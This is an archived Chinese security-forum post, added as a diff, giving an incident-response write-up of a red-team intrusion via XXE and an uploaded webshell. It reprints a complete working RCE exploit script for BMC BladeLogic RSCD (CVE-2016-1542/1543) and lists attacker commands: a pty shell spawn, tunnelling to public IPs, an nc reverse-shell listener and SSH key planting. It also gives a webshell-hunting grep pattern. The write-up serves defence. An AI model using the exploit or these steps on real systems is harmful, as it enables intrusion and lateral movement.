@@ -1,0 +1,250 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>护网-XXE&amp;文件上传应急响应 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>护网-XXE&amp;文件上传应急响应</h1>
+<div class="summary">2020-05-18　·　1 条回复　·　3,119 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2020-05-18 16:43</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>护网-XXE&amp;文件上传应急响应</h1>
+<h2>检测阶段</h2>
+<p>某天某公司应急，从态势感知看到几十条冰蝎触发的告警，因为都是加密的所以也看不出来红队操作的都是什么。从探针上看攻击者丧心病狂的在xxe高并发碰几率，还有一个上传成功的shell，我又看了告警事发前30分钟可疑流量和后30分钟的可疑流量除了冰蝎触发的告警也没有其他能溯源发现问题的。从日志检索上看没看到14的机器有像其他机器横向的攻击迹象，没有？你敢相信，没错就是态势感知没有。所以只能去受害主机上去排查。<br>
+开始对受害主机进行排查，打包所有jsp文件进行排查</p>
+<pre><code>find /cms -name "*.jsp" -exectar-zcvf eee.tar.gz"{}"+
+</code></pre>
+<p>然后开始查shell</p>
+<pre><code>grep -RPn "(passthru|shell_exec|system|phpinfo|base64_decode|chmod|mkdir|fopen|fclose|readfile|php_uname|eval|tcpflood|udpflood|edoced_46esab) *\(" eee
+</code></pre>
+<p>发现服务器/cms/fileupload/temp下有一个名字非常奇怪的jsp，这个目录正常情况下应该是图片，文档什么的出现这个肯定是非常可疑的，所以直接mv掉了<br>
+接着我们在tmp下发现一个非常奇怪的文件g1t.1</p>
+<pre><code>➜  ./g1t.1                                     
+Usage: gettitle -i 192.168.1.1/24 -p 80,443
+Options:
+ -i string
+    iplist like 192.168.1.1/24
+ -p string
+    port like 80,443,8080
+ -t int
+    thread (default 100)
+</code></pre>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/6/6a6e60cff69bd4727948e3705f85cdbcd3e1717a.png" title="3" rel="noopener noreferrer nofollow ugc"><img alt="3" loading="lazy" src="../../../uploads/default/original/2X/6/6a6e60cff69bd4727948e3705f85cdbcd3e1717a.png" width="690"></a></div><br>
+我们发现这很明显就是个ｇｏ写的扫描器，扫的还挺快，11秒１个Ｃ段，我们发现他探测了2181端口和4750端口<br>
+根据和客户了解业务我们知道4750端口BMC服务器自动化RSCD系统，我们在服务器发现了一个BMC.py的文件，直觉告诉我这可能是攻击队的脚本文件，
+<pre><code># Exploit Title: BMC BladeLogic RSCD agent remote exec - XMLRPC version
+# Filename: BMC_rexec.py
+# Github: https://github.com/bao7uo/bmc_bladelogic
+# Date: 2018-01-24
+# Exploit Author: Paul Taylor / Foregenix Ltd
+# Website: http://www.foregenix.com/blog
+# Version: BMC RSCD agent 8.3.00.64
+# CVE: CVE-2016-1542 (BMC-2015-0010), CVE-2016-1543 (BMC-2015-0011)
+# Vendor Advisory: https://docs.bmc.com/docs/ServerAutomation/87/release-notes-and-notices/flashes/notification-of-critical-security-issue-in-bmc-server-automation-cve-2016-1542-cve-2016-1543
+# Tested on: 8.3.00.64
+
+#!/usr/bin/python
+
+# BMC BladeLogic RSCD agent remote exec - XMLRPC version
+# CVE: CVE-2016-1542 (BMC-2015-0010), CVE-2016-1543 (BMC-2015-0011)
+
+# By Paul Taylor / Foregenix Ltd
+
+# Credit: https://github.com/ernw/insinuator-snippets/tree/master/bmc_bladelogic
+# Credit: https://github.com/yaolga
+
+# Credit: Nick Bloor for AWS image for testing :-)
+# https://github.com/NickstaDB/PoC/tree/master/BMC_RSCD_RCE
+
+import socket
+import ssl
+import sys
+import argparse
+import requests
+import httplib
+from requests.packages.urllib3 import PoolManager
+from requests.packages.urllib3.connection import HTTPConnection
+from requests.packages.urllib3.connectionpool import HTTPConnectionPool
+from requests.adapters import HTTPAdapter
+
+
+class MyHTTPConnection(HTTPConnection):
+    def __init__(self, unix_socket_url, timeout=60):
+        HTTPConnection.__init__(self, HOST, timeout=timeout)
+        self.unix_socket_url = unix_socket_url
+        self.timeout = timeout
+
+    def connect(self):
+        self.sock = wrappedSocket
+
+
+class MyHTTPConnectionPool(HTTPConnectionPool):
+    def __init__(self, socket_path, timeout=60):
+        HTTPConnectionPool.__init__(self, HOST, timeout=timeout)
+        self.socket_path = socket_path
+        self.timeout = timeout
+
+    def _new_conn(self):
+        return MyHTTPConnection(self.socket_path, self.timeout)
+
+
+class MyAdapter(HTTPAdapter):
+    def __init__(self, timeout=60):
+        super(MyAdapter, self).__init__()
+        self.timeout = timeout
+
+    def get_connection(self, socket_path, proxies=None):
+        return MyHTTPConnectionPool(socket_path, self.timeout)
+
+    def request_url(self, request, proxies):
+        return request.path_url
+
+
+def optParser():
+    parser = argparse.ArgumentParser(
+                        description="Remote exec " +
+                        "BladeLogic Server Automation RSCD agent"
+                    )
+    parser.add_argument("host", help="IP address of a target system")
+    parser.add_argument(
+            "-p",
+            "--port",
+            type=int,
+            default=4750,
+            help="TCP port (default: 4750)"
+            )
+    parser.add_argument("command", help="Command to execute")
+    opts = parser.parse_args()
+    return opts
+
+
+def sendXMLRPC(host, port, packet, tlsrequest):
+    r = tlsrequest.post(
+            'http://' + host + ':' + str(port) + '/xmlrpc', data=packet
+        )
+    print r.status_code
+    print r.content
+    return
+
+
+intro = """&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;methodCall&gt;&lt;methodName&gt;RemoteServer.intro&lt;/methodName&gt;&lt;params&gt;&lt;param&gt;&lt;value&gt;2016-1-14-18-10-30-3920958&lt;/value&gt;&lt;/param&gt;&lt;param&gt;&lt;value&gt;7&lt;/value&gt;&lt;/param&gt;&lt;param&gt;&lt;value&gt;0;0;21;AArverManagement_XXX_XXX:XXXXXXXX;2;CM;-;-;0;-;1;1;6;SYSTEM;CP1252;&lt;/value&gt;&lt;/param&gt;&lt;param&gt;&lt;value&gt;8.6.01.66&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;&lt;/methodCall&gt;"""
+options = optParser()
+rexec = options.command
+PORT = options.port
+HOST = options.host
+rexec = """&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;methodCall&gt;&lt;methodName&gt;RemoteExec.exec&lt;/methodName&gt;&lt;params&gt;&lt;param&gt;&lt;value&gt;""" + rexec  + """&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;&lt;/methodCall&gt;"""
+
+sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+sock.connect((HOST, PORT))
+
+sock.sendall("TLSRPC")
+wrappedSocket = ssl.wrap_socket(sock)
+
+adapter = MyAdapter()
+s = requests.session()
+s.mount("http://", adapter)
+
+sendXMLRPC(HOST, PORT, intro, s)
+sendXMLRPC(HOST, PORT, rexec, s)
+
+wrappedSocket.close()
+
+</code></pre>
+<p>通过浏览我们发现这很明显就是CVE-2016-1543的exp，这个自动化运维平台托管着几百台服务器，如果攻击队拿下这个应该算是拿到很高的分数了<br>
+我们在/root下发现了.sh_history，诶我一看很可疑，原来红队冰蝎进来之后</p>
+<pre><code>python -c 'import pty;pty.spawn("/bin/sh")'
+</code></pre>
+<p>起了个sh的shell，ntpdate去同步时间，在各种ifconfig探测网断，网络结构，直接find去查找9631584.jsp这个木马文件，然后wget去下载 frps.ini文件进行转发，curl访问</p>
+<pre><code>http://121.x.x.176:8000
+</code></pre>
+<p>端口，netstat -ano查看运行进程，又在find找9631584.jsp这个木马文件，然后回到</p>
+<pre><code>/export/../../../client_war.ear/client.war/xlsfiles/
+</code></pre>
+<p>删掉了所有jsp文件和xls文件，将124.jsp重命名为xwaytest.jsp文件，回到</p>
+<pre><code>/export//../../../client_war.ear/client.war/xlsfiles/
+</code></pre>
+<p>再次删掉了所有jsp文件和xls文件，将124.jsp重命名为xwaytest.jsp文件，cd到tmp目录下启动python端口以及ip扫描器对10.x.x1.1/24网断进行探测，</p>
+<pre><code>ps -efo uid,pid,ppid,pcpu,pmem,vsz,rss,osz,etime,stime,com
+</code></pre>
+<p>来探测僵尸进行（不清楚为什么这么搞，也许是为了搞清楚系统各情况），然后又用</p>
+<pre><code>python对10.x1.x1.1/24发起了扫描
+</code></pre>
+<pre><code>curl http://10.x1.x2.x/Channel/145x17
+</code></pre>
+<p>分别对</p>
+<pre><code>10.x1.x.x0 10.x1.8x.3x 10.x1.x2.2x
+</code></pre>
+<p>进行了ping的连通性测试，又对</p>
+<pre><code>1x.4x.x.x/24
+</code></pre>
+<p>用python扫描器发起的扫描。对</p>
+<pre><code>1x.4x.8x.1/24
+</code></pre>
+<p>进行了扫描，对</p>
+<pre><code>10.x.x2.1/24
+</code></pre>
+<p>发起了扫描并输出txt文件到1011.txt中，对</p>
+<pre><code>10.x.x.1/24
+</code></pre>
+<p>发起了扫描输出文件到yunwei.txt文件中，对</p>
+<pre><code>10.x.0.0
+</code></pre>
+<p>整个b段进行了扫描并输出了txt文件到yunwei2.txt，然后起了nc监听8767反弹shell。</p>
+<p>将自己的ssh密钥写入机器，建立test用户并设置密码，在tmp利用了BMC.py的脚本，</p>
+<pre><code>ssh 127.0.0.1 -I /etc/passwd.
+</code></pre>
+<p>也不知道这是什么迷惑行为<br>
+在</p>
+<pre><code>10.x.1x.1x
+</code></pre>
+<p>机器上发现攻击者使用ping检测网络连通性，</p>
+<pre><code>telnet 121.201.10.53 80
+</code></pre>
+<p>然后就find疯狂在</p>
+<pre><code>/export/../../../../client.war/
+</code></pre>
+<p>找1Aa.xls以及shell.jsp的木马文件，到tmp<br>
+目录下对</p>
+<pre><code>10.x.2x.1/24
+</code></pre>
+<p>进行了80与445端口探测，与此同时还查看了ip地址，主机名，用户id，用户名称，用户登陆，内核版本，当前进程，对</p>
+<pre><code>10.x.1x.1/24
+</code></pre>
+<p>对445 3389端口进行了端口探测，python建立socker5代理端口82反弹到公网</p>
+<pre><code>ip1x.2x.1x.53
+</code></pre>
+<p>利用curl去访问</p>
+<pre><code>http://10.1x.2x.7x5:8080/aaa
+</code></pre>
+<p>中aaa的内容，其实aaa也没什么东西估计就是在探测tomcat版本，</p>
+<pre><code>/tmp/hsperfdata_root/
+</code></pre>
+<p>下启动了ew建立隧道的动作，反弹到1x.2x.1x.53地址，接下来就是一顿反弹shell。</p>
+<h2>抑制阶段</h2>
+<ol>
+<li>删除webshell后门</li>
+<li>升级BCM到最新版本或暂时下架设备</li>
+<li>禁用4750端口</li>
+<li>移除隧道梯子</li>
+<li>删除攻击者在authorized_keys留下的公钥</li>
+<li>修改受感染机器的密码</li>
+</ol>
+<h2>根除阶段</h2>
+<p>根据攻击者收集到的信息，对十几台重要并涉及事件的主机进行排查并清楚，攻击者均已将公钥写入了authorized_keys，并在主机留下了BMC.py的exp脚本，并未发现其他攻击特征和样本。</p>
+<h2>相关安全建议</h2>
+<ol>
+<li>系统、应用相关用户杜绝使用弱口令，应使用高复杂强度的密码，尽量包含大小写字母、数字、特殊符号等的混合密码，加强管理员安全意识，禁止密码重用的情况出现；</li>
+<li>禁止服务器主动发起外部连接请求，对于需要向外部服务器推送共享数据的，应使用白名单的方式，在出口防火墙加入相关策略，对主动连接IP范围进行限制；</li>
+<li>有效加强访问控制ACL策略，细化策略粒度，按区域按业务严格限制各个网络区域以及服务器之间的访问，采用白名单机制只允许开放特定的业务必要端口，其他端口一律禁止访问，仅管理员IP可对管理端口进行访问，如FTP、数据库服务、远程桌面等管理端口；</li>
+<li>部署高级威胁监测设备，及时发现恶意网络流量，同时可进一步加强追踪溯源能力，对安全事件发生时可提供可靠的追溯依据；</li>
+<li>配置并开启相关关键系统、应用日志，对系统日志进行定期异地归档、备份，避免在攻击行为发生时，导致无法对攻击途径、行为进行溯源等，加强安全溯源能力；</li>
+<li>建议在服务器或虚拟化环境上部署虚拟化安全管理系统，提升防恶意软件、防暴力破解等安全防护能力；</li>
+<li>建议安装相应的防病毒软件，及时对病毒库进行更新，并且定期进行全面扫描，加强服务器上的病毒清除能力；</li>
+<li>定期开展对系统、应用以及网络层面的安全评估、渗透测试以及代码审计工作，主动发现目前系统、应用存在的安全隐患；</li>
+<li>加强日常安全巡检制度，定期对系统配置、网络设备配合、安全日志以及安全策略落实情况进行检查，常态化信息安全工作；</li>
+</ol>
+<h2>攻击复现</h2>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/f/f70583b299eb79191762376b373e8d2b9d392a2a.jpeg" title="1" rel="noopener noreferrer nofollow ugc"><img alt="1" loading="lazy" src="../../../uploads/default/original/2X/f/f70583b299eb79191762376b373e8d2b9d392a2a.jpeg" width="664"></a></div> <div class=""><a class="photo" href="../../../uploads/default/original/2X/a/ac4e0ee5826f5913dfb537432e997e3c5f1d59de.jpeg" title="2" rel="noopener noreferrer nofollow ugc"><img alt="2" loading="lazy" src="../../../uploads/default/original/2X/a/ac4e0ee5826f5913dfb537432e997e3c5f1d59de.jpeg" width="667"></a></div></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2020-05-18 21:26</time><a href="#p2" class="number">#2</a></div><div class="text"><p>学到了 😈</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
